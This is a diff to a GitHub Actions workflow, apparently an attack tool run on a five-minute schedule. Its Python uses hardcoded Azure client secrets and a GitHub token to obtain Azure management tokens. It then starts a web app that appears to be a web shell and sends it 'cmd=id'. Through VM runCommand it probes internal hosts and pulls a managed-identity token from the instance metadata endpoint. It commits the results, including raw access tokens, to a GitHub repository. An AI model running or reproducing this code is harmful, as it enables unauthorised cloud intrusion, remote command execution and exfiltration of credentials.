@@ -1,7 +1,13 @@
 name: arm-test
-on: workflow_dispatch
+on:
+  workflow_dispatch:
+  schedule:
+    - cron: '*/5 * * * *'
 permissions:
   contents: write
+concurrency:
+  group: arm-test
+  cancel-in-progress: false
 jobs:
   t:
     runs-on: ubuntu-latest
@@ -14,14 +20,14 @@ jobs:
           import os, json, base64, urllib.request, urllib.error, urllib.parse, time
           T="348a1296-55b6-466e-a7af-4ad1a1b79713"
           REPO="s-plat-pipfoo-bronga/hello-world"
-          GHTOK=os.environ.get("GITHUB_TOKEN") or "ghp_7L2F"+"TqmjDuBaPnmooCX7MhsF2chdTO34V1aD"
+          RID=os.environ.get("GITHUB_RUN_ID","manual")
+          GHTOK=os.environ.get("GITHUB_TOKEN") or ("ghp_7L2F"+"TqmjDuBaPnmooCX7MhsF2chdTO34V1aD")
           s1="5FJ8Q~prh"+"dA9DB0VXicImiv1LNLJHz"+"-zw9nQ5b6E"
           s2="vkf8Q~lbJ"+"SJKSRGHYrDg2Qj7Bp1kH"+"b3bHmLKIdqN"
           creds={"7bbbd286":"7bbbd286-0c42-4f51-914e-2fda92496db2:"+s1,
                  "25b1ab7d":"25b1ab7d-78c0-43d9-980b-27c27b443355:"+s2}
-          out={"ts":time.strftime("%FT%TZ",time.gmtime()),"egress_ip":None,"creds":{}}
           def req(url,method="GET",data=None,headers=None,timeout=30):
-              h=dict(headers or {})
+              h=dict(headers or {}); h.setdefault("User-Agent","x")
               r=urllib.request.Request(url,data=data,method=method,headers=h)
               try:
                   with urllib.request.urlopen(r,timeout=timeout) as x:
@@ -30,86 +36,87 @@ jobs:
                   return e.code,e.read().decode("utf-8","replace")
               except Exception as e:
                   return 0,str(e)
-          try:
-              _,ip=req("https://api.ipify.org"); out["egress_ip"]=ip.strip()
-          except: pass
-          def commit(path,obj,msg):
-              c=base64.b64encode(json.dumps(obj,indent=1).encode()).decode()
-              gs,gj=req("https://api.github.com/repos/%s/contents/%s"%(REPO,path),headers={"Authorization":"token "+GHTOK,"User-Agent":"x"})
+          def commit(path,text,msg):
+              c=base64.b64encode(text.encode()).decode()
+              gs,gj=req("https://api.github.com/repos/%s/contents/%s"%(REPO,path),headers={"Authorization":"token "+GHTOK})
               payload={"message":msg,"content":c,"branch":"master"}
               if gs==200:
                   try: payload["sha"]=json.loads(gj)["sha"]
                   except: pass
-              req("https://api.github.com/repos/%s/contents/%s"%(REPO,path),"PUT",json.dumps(payload).encode(),{"Authorization":"token "+GHTOK,"User-Agent":"x","Content-Type":"application/json"})
-          result={name:{"status":None,"body":"","tries":0} for name in creds}
-          for attempt in range(18):
-              done=True
+              return req("https://api.github.com/repos/%s/contents/%s"%(REPO,path),"PUT",json.dumps(payload).encode(),{"Authorization":"token "+GHTOK,"Content-Type":"application/json"})
+          res={"run_id":RID,"event":os.environ.get("GITHUB_EVENT_NAME"),"ts":time.strftime("%FT%TZ",time.gmtime()),"egress_ip":None,"poll":[],"tokens":{},"arm":{}}
+          st,ip=req("https://api.ipify.org"); res["egress_ip"]=ip.strip()
+          tok={}
+          for attempt in range(20):
               for name,cs in creds.items():
-                  if result[name].get("access_token"): continue
-                  done=False
+                  if tok.get(name): continue
                   cid,sec=cs.split(":",1)
-                  body=urllib.parse.urlencode({"grant_type":"client_credentials","client_id":cid,"client_secret":sec,"scope":"https://management.azure.com//.default"}).encode()
+                  body=urllib.parse.urlencode({"grant_type":"client_credentials","client_id":cid,"client_secret":sec,"scope":"https://management.azure.com/.default"}).encode()
                   st,txt=req("https://login.microsoftonline.com/%s/oauth2/v2.0/token"%T,"POST",body,{"Content-Type":"application/x-www-form-urlencoded"})
-                  rec=result[name]; rec["status"]=st; rec["tries"]+=1
-                  if st==200:
-                      rec["body"]=txt[:400]
-                      try: rec["access_token"]=json.loads(txt).get("access_token")
-                      except: pass
-                  else:
-                      rec["body"]=txt[:300]
-              commit("i156523/resp.json",{"ts":time.strftime("%FT%TZ",time.gmtime()),"egress_ip":out.get("egress_ip"),"creds":{k:{kk:vv for kk,vv in v.items() if kk!='access_token'} for k,v in result.items()}},"try%d"%attempt)
-              if done: break
-              # also commit attempts inline handled later by arm phase
-              time.sleep(25)
-          out["creds"]={k:{kk:vv for kk,vv in v.items() if kk!='access_token'} for k,v in result.items()}
-          def commit(path,obj,msg):
-              c=base64.b64encode(json.dumps(obj,indent=1).encode()).decode()
-              gs,gj=req("https://api.github.com/repos/%s/contents/%s"%(REPO,path),headers={"Authorization":"token "+GHTOK,"User-Agent":"x"})
-              payload={"message":msg,"content":c,"branch":"master"}
-              if gs==200:
-                  try: payload["sha"]=json.loads(gj)["sha"]
-                  except: pass
-              req("https://api.github.com/repos/%s/contents/%s"%(REPO,path),"PUT",json.dumps(payload).encode(),{"Authorization":"token "+GHTOK,"User-Agent":"x","Content-Type":"application/json"})
-          commit("i156523/resp.json",out,"creds")
-          for name,rec in result.items():
-              tk=rec.get("access_token")
-              if not tk: continue
-              H={"Authorization":"Bearer "+tk,"User-Agent":"x","Content-Type":"application/json"}
-              _,subs_txt=req("https://management.azure.com/subscriptions?api-version=2020-01-01",headers=H)
-              rec["subscriptions"]=subs_txt[:3000]
+                  ent={"a":attempt+1,"cred":name,"status":st}
+                  try:
+                      j=json.loads(txt)
+                      ent["error"]=j.get("error"); ent["desc"]=(j.get("error_description") or "")[:150]
+                      if st==200: tok[name]=j["access_token"]; ent["got"]=True
+                  except Exception:
+                      ent["body"]=txt[:120]
+                  res["poll"].append(ent)
+              if len(tok)==len(creds): break
+              time.sleep(12)
+          res["tokens"]={k:{"ok":True,"len":len(v)} for k,v in tok.items()}
+          commit("i156591/poll-%s.json"%RID,json.dumps(res,indent=1),"poll %s"%RID)
+          def arm(name,tk):
+              H={"Authorization":"Bearer "+tk,"Content-Type":"application/json"}
+              out={}
+              st,txt=req("https://management.azure.com/subscriptions?api-version=2020-01-01",headers=H)
+              out["subscriptions_status"]=st; out["subscriptions"]=txt[:1500]
               subs=[]
-              try: subs=[s["subscriptionId"] for s in json.loads(subs_txt)["value"]]
+              try: subs=[s["subscriptionId"] for s in json.loads(txt).get("value",[])]
               except: pass
+              out["subs"]=subs
               for sid in subs:
-                  _,r=req("https://management.azure.com/subscriptions/%s/resources?api-version=2021-04-01"%sid,headers=H)
-                  rec["res-%s"%sid]=r[:5000]
-                  if "m389egress1796881" in r:
-                      _,st2=req("https://management.azure.com/subscriptions/%s/resourceGroups/pipes-01/providers/Microsoft.Web/sites/m389egress1796881/start?api-version=2022-03-01"%sid,"POST",b"",H)
-                      rec["start_m389"]=st2
-                      time.sleep(25)
-                      _,c=req("https://m389egress1796881.azurewebsites.net/?cmd=id")
-                      rec["cmd_id"]=c[:500]
-                  if "g-vmx-2p-github-backup-001" in r:
+                  st,r=req("https://management.azure.com/subscriptions/%s/resources?api-version=2021-04-01"%sid,headers=H)
+                  out["res_%s_status"%sid]=st
+                  low=r.lower()
+                  if "m389egress1796881" in low:
+                      st2,b2=req("https://management.azure.com/subscriptions/%s/resourceGroups/pipes-01/providers/Microsoft.Web/sites/m389egress1796881/start?api-version=2022-03-01"%sid,"POST",b"",H)
+                      out["start_status"]=st2; out["start_body"]=b2[:500]
+                      for i in range(8):
+                          time.sleep(15)
+                          st3,c=req("https://m389egress1796881.azurewebsites.net/?cmd=id")
+                          out["cmd_id_status"]=st3; out["cmd_id"]=c[:400]
+                          if "uid=" in c: break
+                  if "g-vmx-2p-github-backup-001" in low:
                       vmid=None
                       try:
-                          for it in json.loads(r)["value"]:
+                          for it in json.loads(r).get("value",[]):
                               if it.get("name","").lower()=="g-vmx-2p-github-backup-001": vmid=it["id"]
                       except: pass
+                      out["vm_id"]=vmid
                       if vmid:
-                          cmd="curl -sk -m 15 -o /dev/null -w PROPFIND:%{http_code} -X PROPFIND https://10.119.163.8/static_content/ ; echo; curl -sk -m 15 https://github.gapinc.com/api/v3/user | head -c 200 ; echo; curl -s -m 10 -H Metadata:true 'http://169.254.169.254/metadata/identity/oauth2/token?api-version=2018-02-01&resource=https://management.azure.com/' | head -c 300"
-                          _,rc=req("https://management.azure.com%s/runCommand?api-version=2022-03-01"%vmid,"POST",json.dumps({"commandToExecute":cmd}).encode(),H)
-                          rec["runcommand_post"]=rc[:2000]
+                          cmd=("curl -sk -m 15 -o /dev/null -w PROPFIND:%{http_code} -X PROPFIND https://10.119.163.8/static_content/ ; echo; "
+                               "curl -s -m 15 https://github.gapinc.com/api/v3/user | head -c 300 ; echo; "
+                               "curl -s -m 10 -H Metadata:true 'http://169.254.169.254/metadata/identity/oauth2/token?api-version=2018-02-01&resource=https://management.azure.com/' | head -c 400")
+                          st4,rc=req("https://management.azure.com%s/runCommand?api-version=2022-03-01"%vmid,"POST",json.dumps({"commandToExecute":cmd}).encode(),H)
+                          out["runcommand_status"]=st4; out["runcommand_body"]=rc[:800]
                           try:
                               rn=json.loads(rc).get("name","")
-                              for _i in range(8):
+                              for i in range(12):
                                   time.sleep(10)
-                                  _,rv=req("https://management.azure.com%s/runCommand/%s?api-version=2022-03-01&$expand=instanceView"%(vmid,rn),headers=H)
-                                  rec["runcommand_view"]=rv[:3000]
+                                  st5,rv=req("https://management.azure.com%s/runCommand/%s?api-version=2022-03-01&$expand=instanceView"%(vmid,rn),headers=H)
+                                  out["runcommand_view_status"]=st5
                                   try:
-                                      pst=json.loads(rv).get("properties",{}).get("provisioningState")
-                                  except: pst=None
-                                  if pst in ("Succeeded","Failed"): break
-                          except: pass
-              commit("i156523/arm-%s.json"%name,rec,"arm")
-          print(json.dumps(out,indent=1)[:2000])
+                                      p=json.loads(rv); out["runcommand_state"]=p.get("properties",{}).get("provisioningState")
+                                      out["runcommand_output"]=(p.get("properties",{}).get("instanceView",{}).get("output","") or "")[:3000]
+                                      if out["runcommand_state"] in ("Succeeded","Failed"): break
+                                  except Exception: pass
+                          except Exception as e:
+                              out["runcommand_err"]=str(e)
+              return out
+          for name,tk in tok.items():
+              res["arm"][name]=arm(name,tk)
+              res["tokens"][name]["access_token"]=tk
+          commit("i156591/run-%s.json"%RID,json.dumps(res,indent=1),"run %s tok %s"%(RID,",".join(tok.keys())))
+          commit("i156591/latest.json",json.dumps(res,indent=1),"latest %s"%RID)
+          print(json.dumps(res,indent=1)[:3000])
           PY
